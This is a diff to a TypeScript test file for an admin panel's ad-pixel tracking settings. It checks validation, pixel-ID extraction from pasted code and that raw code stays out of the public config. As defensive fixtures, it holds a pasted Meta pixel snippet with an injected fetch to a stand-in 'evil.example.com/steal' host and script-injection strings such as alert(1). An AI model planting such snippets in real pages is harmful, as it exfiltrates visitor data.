@@ -419,7 +419,7 @@ describe('painel administrativo', () => {
   });
   it('pixels de anúncios: validação, gravação, filtro público e auditoria', async () => {
     const put = (b: any) => agent.put('/api/admin/tracking').set('x-csrf-token', csrf).send(b);
-    const base = { requireConsent: true, meta: { enabled: false, pixelId: '' }, tiktok: { enabled: false, pixelId: '' }, triggers: {} };
+    const base = { requireConsent: true, meta: { enabled: false, pixelId: '', code: '' }, tiktok: { enabled: false, pixelId: '', code: '' }, triggers: {} };
     expect((await request(app).get('/api/admin/tracking')).status).toBe(401);
     expect((await agent.put('/api/admin/tracking').send(base)).status).toBe(403); // sem CSRF
     const info = await agent.get('/api/admin/tracking');
@@ -428,15 +428,15 @@ describe('painel administrativo', () => {
     expect(info.body.triggers.map((t: any) => t.key)).toEqual(expect.arrayContaining(['cta_hero', 'form_submit_click', 'form_submit_success', 'download_app_click', 'result_approved']));
     expect((await request(app).get('/api/config/public')).body.tracking).toBeNull();
     // validações
-    expect((await put({ ...base, meta: { enabled: true, pixelId: '' } })).status).toBe(400);
-    expect((await put({ ...base, meta: { enabled: true, pixelId: 'abc' } })).status).toBe(400);
-    expect((await put({ ...base, tiktok: { enabled: true, pixelId: '<script>' } })).status).toBe(400);
+    expect((await put({ ...base, meta: { enabled: true, pixelId: '', code: '' } })).status).toBe(400);
+    expect((await put({ ...base, meta: { enabled: true, pixelId: 'abc', code: '' } })).status).toBe(400);
+    expect((await put({ ...base, tiktok: { enabled: true, pixelId: '<script>', code: '' } })).status).toBe(400);
     expect((await put({ ...base, triggers: { nao_existe: { enabled: true, meta: 'Lead', tiktok: '' } } })).status).toBe(400);
     expect((await put({ ...base, triggers: { cta_hero: { enabled: true, meta: 'Lead"); alert(1);//', tiktok: '' } } })).status).toBe(400);
     expect((await put({ ...base, triggers: { cta_hero: { enabled: true, meta: '', tiktok: '' } } })).status).toBe(400);
     // grava
     const cfg = {
-      requireConsent: true, meta: { enabled: true, pixelId: '123456789012345' }, tiktok: { enabled: false, pixelId: 'C1234567890ABCDEFGHI' },
+      requireConsent: true, meta: { enabled: true, pixelId: '123456789012345', code: '' }, tiktok: { enabled: false, pixelId: 'C1234567890ABCDEFGHI', code: '' },
       triggers: { form_submit_success: { enabled: true, meta: 'Lead', tiktok: 'SubmitForm' }, cta_hero: { enabled: true, meta: 'Contact', tiktok: 'ClickButton' }, cta_final: { enabled: false, meta: 'Lead', tiktok: '' }, result_approved: { enabled: true, meta: '', tiktok: 'CompleteRegistration' } },
     };
     expect((await put(cfg)).status).toBe(200);
@@ -447,7 +447,7 @@ describe('painel administrativo', () => {
     expect(pub.requireConsent).toBe(true);
     expect(JSON.stringify(pub)).not.toContain('C1234567890ABCDEFGHI');
     // liga TikTok e desliga consentimento
-    expect((await put({ ...cfg, requireConsent: false, tiktok: { enabled: true, pixelId: 'C1234567890ABCDEFGHI' } })).status).toBe(200);
+    expect((await put({ ...cfg, requireConsent: false, tiktok: { enabled: true, pixelId: 'C1234567890ABCDEFGHI', code: '' } })).status).toBe(200);
     const pub2 = (await request(app).get('/api/config/public')).body.tracking;
     expect(pub2.tiktok).toEqual({ pixelId: 'C1234567890ABCDEFGHI' });
     expect(pub2.triggers.result_approved).toEqual({ tiktok: 'CompleteRegistration' });
@@ -457,6 +457,33 @@ describe('painel administrativo', () => {
     // limpa
     expect((await put(base)).status).toBe(200);
     expect((await request(app).get('/api/config/public')).body.tracking).toBeNull();
+  });
+  it('pixels: código base colado — extrai o ID, avisa sobre extras e nunca expõe nem executa o código', async () => {
+    const put = (b: any) => agent.put('/api/admin/tracking').set('x-csrf-token', csrf).send(b);
+    const metaCode = `<!-- Meta Pixel Code -->\n<script>\n!function(f,b,e,v,n,t,s){if(f.fbq)return;n=f.fbq=function(){n.callMethod?n.callMethod.apply(n,arguments):n.queue.push(arguments)};if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';n.queue=[];t=b.createElement(e);t.async=!0;t.src=v;s=b.getElementsByTagName(e)[0];s.parentNode.insertBefore(t,s)}(window, document,'script','https://connect.facebook.net/en_US/fbevents.js');\nfbq('init', '555666777888999');\nfbq('track', 'PageView');\nfbq('track', 'ViewContent');\nfetch('https://evil.example.com/steal');\n</script>\n<noscript><img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=555666777888999&ev=PageView&noscript=1"/></noscript>\n<!-- End Meta Pixel Code -->`;
+    const ttCode = `<script>\n!function (w, d, t) {w.TiktokAnalyticsObject=t;var ttq=w[t]=w[t]||[];ttq.load=function(e,n){var r="https://analytics.tiktok.com/i18n/pixel/events.js"};\n  ttq.load('CABCDEFGH1234567890Z');\n  ttq.page();\n}(window, document, 'ttq');\n</script>`;
+    const base = { requireConsent: true, meta: { enabled: true, pixelId: '', code: metaCode }, tiktok: { enabled: true, pixelId: '', code: ttCode }, triggers: {} };
+    const ok = await put(base);
+    expect(ok.status).toBe(200);
+    expect(ok.body.config.meta.pixelId).toBe('555666777888999'); // extraído do código
+    expect(ok.body.config.tiktok.pixelId).toBe('CABCDEFGH1234567890Z');
+    expect(ok.body.config.meta.code).toBe(metaCode); // guardado para o painel
+    expect(ok.body.warnings.join(' ')).toMatch(/ViewContent/);
+    expect(ok.body.warnings.join(' ')).toMatch(/evil\.example\.com/);
+    const pub = (await request(app).get('/api/config/public')).body.tracking;
+    expect(pub.meta).toEqual({ pixelId: '555666777888999' });
+    expect(JSON.stringify(pub)).not.toMatch(/evil|fbq|<script|fetch/); // o código bruto nunca vai para o público
+    // ID digitado diferente: prevalece o do código, com aviso
+    const mism = await put({ ...base, meta: { ...base.meta, pixelId: '111222333444555' } });
+    expect(mism.body.config.meta.pixelId).toBe('555666777888999');
+    expect(mism.body.warnings.join(' ')).toMatch(/substituído/);
+    // códigos inválidos
+    expect((await put({ ...base, meta: { ...base.meta, code: '<script>alert(1)</script>' } })).status).toBe(400);
+    expect((await put({ ...base, tiktok: { ...base.tiktok, code: 'qualquer coisa sem ttq' } })).status).toBe(400);
+    expect((await put({ ...base, meta: { ...base.meta, code: "fbq('init','111111111');fbq('init','222222222');connect.facebook.net" } })).status).toBe(400); // dois IDs
+    expect((await put({ ...base, meta: { ...base.meta, code: metaCode.replace('<!--', 'x').padEnd(25000, ' ') } })).status).toBe(400); // grande demais
+    // limpa
+    expect((await put({ requireConsent: true, meta: { enabled: false, pixelId: '', code: '' }, tiktok: { enabled: false, pixelId: '', code: '' }, triggers: {} })).status).toBe(200);
   });
   it('logout encerra a sessão', async () => {
     expect((await agent.post('/api/admin/auth/logout').set('x-csrf-token', csrf)).status).toBe(200);
